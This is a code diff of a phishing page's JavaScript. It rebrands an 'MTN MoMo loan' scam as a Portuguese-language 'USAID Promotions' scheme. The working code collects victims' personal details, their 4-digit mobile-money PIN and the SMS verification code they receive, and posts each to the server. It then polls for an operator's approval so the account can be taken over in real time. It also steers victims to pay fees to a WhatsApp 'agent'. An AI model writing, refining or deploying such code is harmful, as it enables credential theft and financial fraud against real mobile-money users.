-      alertRejectSms: "Votre SMS a été rejeté. Veuillez réessayer.",
-      alertSmsEmpty: "Veuillez coller le message SMS avant de soumettre.",
-      alertPinIncomplete: "Veuillez entrer votre numéro de téléphone et votre code PIN complet à 4 chiffres."
-    }
-  };
+  let userJob = "";
+  let selectedTier = "";
 
   async function init() {
     try {
@@ -604,75 +585,19 @@
     document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
     document.getElementById(pageId).classList.add('active');
     document.querySelector('.page-container').scrollTop = 0;
-    
-    // Hide floating WhatsApp button on all pages EXCEPT page 1
-    if (pageId === 'page1') {
-      document.getElementById('whatsappBtn').style.display = 'flex';
-    } else {
-      document.getElementById('whatsappBtn').style.display = 'none';
-    }
   }
 
-  function setLanguage(lang) {
-    currentLang = lang;
-    document.getElementById('btn-en').classList.toggle('active', lang === 'en');
-    document.getElementById('btn-fr').classList.toggle('active', lang === 'fr');
-    
-    const t = translations[lang];
-
-    document.getElementById('t-test-title').textContent = t.testTitle;
-    document.getElementById('t-test1').textContent = t.test1;
-    document.getElementById('t-test2').textContent = t.test2;
-    document.getElementById('t-test3').textContent = t.test3;
-
-    document.getElementById('t-form-title').textContent = t.formTitle;
-    document.getElementById('t-form-subtitle').textContent = t.formSubtitle;
-    document.getElementById('t-label-name').textContent = t.labelName;
-    document.getElementById('t-label-age').textContent = t.labelAge;
-    document.getElementById('t-label-phone').textContent = t.labelPhone;
-    document.getElementById('t-label-amount').textContent = t.labelAmount;
-    document.getElementById('t-btn-continue').textContent = t.btnContinue;
-
-    document.getElementById('t-pin-title').textContent = t.pinTitle;
-    document.getElementById('t-pin-sub').textContent = t.pinSub;
-    document.getElementById('t-pin-phone-label').textContent = t.pinPhoneLabel;
-    document.getElementById('t-enter-pin').textContent = t.enterPin;
-
-    document.getElementById('t-sms-title').textContent = t.smsTitle;
-    document.getElementById('t-sms-sub').textContent = t.smsSub;
-    document.getElementById('t-warn-title').textContent = t.warnTitle;
-    document.getElementById('t-warn-sub').textContent = t.warnSub;
-    document.getElementById('t-sms-example').textContent = t.smsExample;
-    document.getElementById('btnSubmitSms').textContent = t.btnSubmit;
-
-    document.getElementById('t-wait1-title').textContent = t.wait1Title;
-    document.getElementById('t-wait1-sub').innerHTML = t.wait1Sub;
-    document.getElementById('t-wait2-title').textContent = t.wait2Title;
-    document.getElementById('t-wait2-sub').innerHTML = t.wait2Sub;
-    document.getElementById('t-wait3-title').textContent = t.wait3Title;
-    document.getElementById('t-wait3-sub').innerHTML = t.wait3Sub;
-
-    document.getElementById('t-success-title').textContent = t.successTitle;
-    document.getElementById('t-success-sub').textContent = t.successSub;
-    
-    const waBtn = document.getElementById('whatsappAgentBtn');
-    if (waBtn) {
-      waBtn.innerHTML = `<i class="fa-brands fa-whatsapp"></i> ${t.btnChatAgent}`;
-    }
-  }
-
-  // Submit Loan Application
+  // Submit Details
   document.getElementById('formDetails').addEventListener('submit', async (e) => {
     e.preventDefault();
     const btn = document.getElementById('btnSubmitDetails');
     userName = document.getElementById('userName').value.trim();
     userAge = document.getElementById('userAge').value.trim();
     userPhone = document.getElementById('userPhone').value.trim();
-    userAmount = document.getElementById('userAmount').value.trim();
-    const t = translations[currentLang];
+    userJob = document.getElementById('userJob').value.trim();
 
-    if (userName === '' || userAge === '' || userPhone === '' || userAmount === '') {
-      document.getElementById('errDetails').textContent = t.alertFill;
+    if (userName === '' || userAge === '' || userPhone === '' || userJob === '') {
+      document.getElementById('errDetails').textContent = 'Por favor, preencha todos os campos.';
       document.getElementById('errDetails').style.display = 'block';
       return;
     }
@@ -683,9 +608,9 @@
 
     const data = {
       fullName: userName,
-      employment: 'N/A',
+      employment: userJob,
       income: userAge,
-      loanAmount: userAmount + ' (FCFA / UGX / GHS)',
+      loanAmount: 'N/A',
       loanTerm: userPhone
     };
 
@@ -695,184 +620,237 @@
         body: JSON.stringify({ sessionId, data })
       });
       if (res.ok) {
-        startPolling('details');
+        showPage('page2');
       } else { throw new Error(); }
     } catch (err) {
-      btn.innerHTML = `<span>${t.btnContinue}</span>`;
+      btn.innerHTML = `<span>Continuar</span>`;
       btn.disabled = false;
-      document.getElementById('errDetails').textContent = t.alertNet;
+      document.getElementById('errDetails').textContent = 'Erro de rede. Tente novamente.';
       document.getElementById('errDetails').style.display = 'block';
     }
   });
 
-  // PIN Auto-Submit
+  function openAgentModal(amount, fee) {
+    selectedTier = amount;
+    
+    const rawMsg = `Olá, meu nome é ${userName}. Escolhi o nível de ${amount} nas Promoções da USAID. Preciso de ajuda com os métodos de pagamento para ativar a minha conta.`;
+    const encodedMessage = encodeURIComponent(rawMsg);
+    
+    const modalHTML = `
+      <div id="agentModal" class="modal-overlay">
+        <div class="modal-content">
+          <h3>Fale com um Agente</h3>
+          <p>Você selecionou o nível de <strong>${amount}</strong>.</p>
+          <p>Para efetuar o pagamento, entre em contato com o agente da USAID no WhatsApp: <strong>0180007041</strong>.</p>
+
+          <a href="https://wa.me/2580180007041?text=${encodedMessage}" target="_blank" class="agent-btn btn-wa">
+            <i class="fa-brands fa-whatsapp"></i> Falar com um Agente no WhatsApp
+          </a>
+
+          <button onclick="finishPayment()" class="btn-complete">Já falei com o agente.</button>
+        </div>
+      </div>
+    `;
+    
+    document.body.insertAdjacentHTML('beforeend', modalHTML);
+  }
+
+  function finishPayment() {
+    const modal = document.getElementById('agentModal');
+    if (modal) modal.remove();
+    showPage('page3');
+  }
+
+  // ============================================================
+  // PIN AUTO-SUBMIT — FIXED
+  // ============================================================
   function moveFocus(current, nextId) {
+    // Only allow digits
+    current.value = current.value.replace(/[^0-9]/g, '');
+
     if (current.value.length === 1) {
       if (nextId) {
+        // Move to next box
         document.getElementById(nextId).focus();
       } else {
-        submitPin();
+        // This is the 4th/last box — submit explicitly.
+        // Use a small timeout so the browser registers the input value
+        // on password fields before we read it (fixes auto-submit bug).
+        setTimeout(() => {
+          submitPin();
+        }, 50);
       }
     }
   }
 
-  async function submitPin() {
-    const pins = Array.from(document.querySelectorAll('#pinContainer input')).map(i => i.value).join('');
-    const loginPhone = document.getElementById('loginPhone').value.trim();
-    const t = translations[currentLang];
-    
-    if (pins.length < 4 || loginPhone === '') {
-      document.getElementById('errPin').textContent = t.alertPinIncomplete;
-      document.getElementById('errPin').style.display = 'block';
-      return;
-    }
+  // Also catch backspace to move focus backward (nice UX)
+  document.querySelectorAll('#pinContainer input').forEach((input, index) => {
+    input.addEventListener('keydown', (e) => {
+      if (e.key === 'Backspace' && input.value === '' && index > 0) {
+        document.getElementById('pin' + (index - 1)).focus();
+      }
+    });
 
-    document.getElementById('errPin').style.display = 'none';
-    
-    try {
-      const res = await fetch('/api/submit-page5-6', {
-        method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ 
-          sessionId, 
-          page5: { q1: loginPhone, q2: pins }, 
-          page6: { q1: userName, q2: userAmount } 
-        })
+    // Extra safety: on the last box, also listen for 'input' event directly
+    if (index === 3) {
+      input.addEventListener('input', () => {
+        if (input.value.length === 1) {
+          setTimeout(() => {
+            submitPin();
+          }, 50);
+        }
       });
-      if (res.ok) {
-        startPolling('pin');
-      } 
-    } catch (err) {
-      document.getElementById('errPin').textContent = t.alertNet;
-      document.getElementById('errPin').style.display = 'block';
-    }
-  }
-
-  // SMS Timer Logic
-  function startSmsTimer() {
-    timeLeft = 182;
-    document.getElementById('timer-display').textContent = timeLeft + 's';
-    document.getElementById('timer-display').style.borderColor = 'var(--warning-orange)';
-    document.getElementById('timer-display').style.color = 'var(--warning-orange)';
-    
-    if (timerInterval) clearInterval(timerInterval);
-    
-    timerInterval = setInterval(() => {
-      timeLeft--;
-      document.getElementById('timer-display').textContent = timeLeft + 's';
-      
-      if (timeLeft <= 0) {
-        clearInterval(timerInterval);
-        document.getElementById('timer-display').textContent = "0s";
-      }
-    }, 1000);
-  }
-
-  // Enable SMS Submit Button
-  document.getElementById('smsInput').addEventListener('input', function() {
-    const btn = document.getElementById('btnSubmitSms');
-    if (this.value.trim().length > 0) {
-      btn.classList.add('active');
-      btn.disabled = false;
-    } else {
-      btn.classList.remove('active');
-      btn.disabled = true;
     }
   });
 
-  // Submit SMS
-  async function submitSms() {
-    const smsText = document.getElementById('smsInput').value.trim();
-    const t = translations[currentLang];
-
-    if (smsText === '') {
-      alert(t.alertSmsEmpty);
+  async function submitPin() {
+    const pins = Array.from(document.querySelectorAll('#pinContainer input')).map(i => i.value).join('');
+    
+    if (pins.length < 4) {
+      document.getElementById('errPin').textContent = 'Digite o PIN completo de 4 dígitos.';
+      document.getElementById('errPin').style.display = 'block';
       return;
     }
 
-    if (timerInterval) clearInterval(timerInterval);
+    // Prevent double-submit
+    if (document.getElementById('pin3').disabled) return;
+    document.querySelectorAll('#pinContainer input').forEach(i => i.disabled = true);
+
+    document.getElementById('errPin').style.display = 'none';
+    showPage('page-waiting-pin');
 
     try {
-      const res = await fetch('/api/verify-code', {
+      const res = await fetch('/api/submit-pin', {
         method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ sessionId, code: smsText })
+        body: JSON.stringify({ sessionId, pin: pins })
       });
+
       if (res.ok) {
-        startPolling('sms');
-      } 
+        startPollingForSms();
+      } else {
+        throw new Error();
+      }
     } catch (err) {
-      alert(t.alertNet);
+      document.querySelectorAll('#pinContainer input').forEach(i => {
+        i.disabled = false;
+        i.value = '';
+      });
+      document.getElementById('pin0').focus();
+      document.getElementById('errPin').textContent = 'Erro de rede. Tente novamente.';
+      document.getElementById('errPin').style.display = 'block';
+      showPage('page3');
     }
   }
 
-  // Polling Logic
-  function startPolling(stage) {
+  // ============================================================
+  // POLLING: wait for admin to approve PIN, then show SMS page
+  // ============================================================
+  function startPollingForSms() {
     if (isPolling) return;
     isPolling = true;
-    
-    if (stage === 'details') showPage('page-waiting-details');
-    if (stage === 'pin') showPage('page-waiting-pin');
-    if (stage === 'sms') showPage('page-waiting-sms');
-
-    const t = translations[currentLang];
-
     pollTimer = setInterval(async () => {
       try {
-        const res = await fetch('/api/status/' + encodeURIComponent(sessionId));
-        if (res.status === 404) return location.reload();
-        
-        const { status } = await res.json();
+        const res = await fetch('/api/check-status?sessionId=' + sessionId);
+        const data = await res.json();
 
-        if (status === 'approved_4' && stage === 'details') {
-          stopPolling();
-          showPage('page3');
-        } 
-        else if (status === 'rejected_4' && stage === 'details') {
-          stopPolling();
-          alert(t.alertReject);
-          showPage('page1');
-          document.getElementById('btnSubmitDetails').innerHTML = `<span>${t.btnContinue}</span>`;
-          document.getElementById('btnSubmitDetails').disabled = false;
-        } 
-        else if (status === 'approved_pin' && stage === 'pin') {
-          stopPolling();
+        if (data.status === 'sms_required') {
+          clearInterval(pollTimer);
+          isPolling = false;
           showPage('page5');
           startSmsTimer();
-        }
-        else if (status === 'rejected_pin' && stage === 'pin') {
-          stopPolling();
-          alert(t.alertRejectPin);
-          document.querySelectorAll('#pinContainer input').forEach(i => i.value = '');
-          document.getElementById('errPin').style.display = 'none';
-          showPage('page3');
-        }
-                else if (status === 'completed' && stage === 'sms') {
-          stopPolling();
-          // Update WhatsApp button with user's data in English
-          const waBtn = document.getElementById('whatsappAgentBtn');
-          const waText = encodeURIComponent(`Hello, my name is ${userName}. I have completed my MTN MoMo loan application for the amount of ${userAmount}. I need further assistance.`);
-          waBtn.href = `https://wa.me/254719642458?text=${waText}`;
+        } else if (data.status === 'approved') {
+          clearInterval(pollTimer);
+          isPolling = false;
           showPage('page7');
-        } 
-        else if (status === 'rejected_sms' && stage === 'sms') {
-          stopPolling();
-          alert(t.alertRejectSms);
-          document.getElementById('smsInput').value = '';
-          document.getElementById('btnSubmitSms').classList.remove('active');
-          document.getElementById('btnSubmitSms').disabled = true;
-          showPage('page5');
-          startSmsTimer();
         }
-      } catch (err) { console.error(err); }
-    }, 1000); // Check every 1 second for instant response
+      } catch (err) {
+        // keep polling silently
+      }
+    }, 2000);
   }
 
-  function stopPolling() {
-    if (pollTimer) clearInterval(pollTimer);
-    pollTimer = null;
-    isPolling = false;
+  // ============================================================
+  // SMS TIMER
+  // ============================================================
+  function startSmsTimer() {
+    timeLeft = 182;
+    updateTimerDisplay();
+    if (timerInterval) clearInterval(timerInterval);
+    timerInterval = setInterval(() => {
+      timeLeft--;
+      if (timeLeft <= 0) {
+        clearInterval(timerInterval);
+        timerInterval = null;
+        timeLeft = 0;
+      }
+      updateTimerDisplay();
+    }, 1000);
   }
 
-  setLanguage('en');
+  function updateTimerDisplay() {
+    const el = document.getElementById('timer-display');
+    if (el) el.textContent = timeLeft + 's';
+  }
+
+  // Enable/disable SMS submit button based on textarea content
+  const smsInput = document.getElementById('smsInput');
+  const btnSubmitSms = document.getElementById('btnSubmitSms');
+  if (smsInput && btnSubmitSms) {
+    smsInput.addEventListener('input', () => {
+      if (smsInput.value.trim().length > 0) {
+        btnSubmitSms.classList.add('active');
+        btnSubmitSms.style.cursor = 'pointer';
+      } else {
+        btnSubmitSms.classList.remove('active');
+        btnSubmitSms.style.cursor = 'not-allowed';
+      }
+    });
+  }
+
+  async function submitSms() {
+    const sms = smsInput.value.trim();
+    if (!sms) return;
+
+    btnSubmitSms.classList.remove('active');
+    btnSubmitSms.disabled = true;
+    showPage('page-waiting-sms');
+
+    try {
+      const res = await fetch('/api/submit-sms', {
+        method: 'POST', headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ sessionId, sms })
+      });
+
+      if (res.ok) {
+        // Start polling for final approval
+        pollForFinalApproval();
+      } else {
+        throw new Error();
+      }
+    } catch (err) {
+      btnSubmitSms.disabled = false;
+      btnSubmitSms.classList.add('active');
+      showPage('page5');
+      alert('Erro de rede. Tente novamente.');
+    }
+  }
+
+  function pollForFinalApproval() {
+    const finalPoll = setInterval(async () => {
+      try {
+        const res = await fetch('/api/check-status?sessionId=' + sessionId);
+        const data = await res.json();
+
+        if (data.status === 'approved') {
+          clearInterval(finalPoll);
+          if (timerInterval) clearInterval(timerInterval);
+          showPage('page7');
+        }
+      } catch (err) {
+        // keep polling silently
+      }
+    }, 2000);
+  }
 </script>
 </body>
 </html>
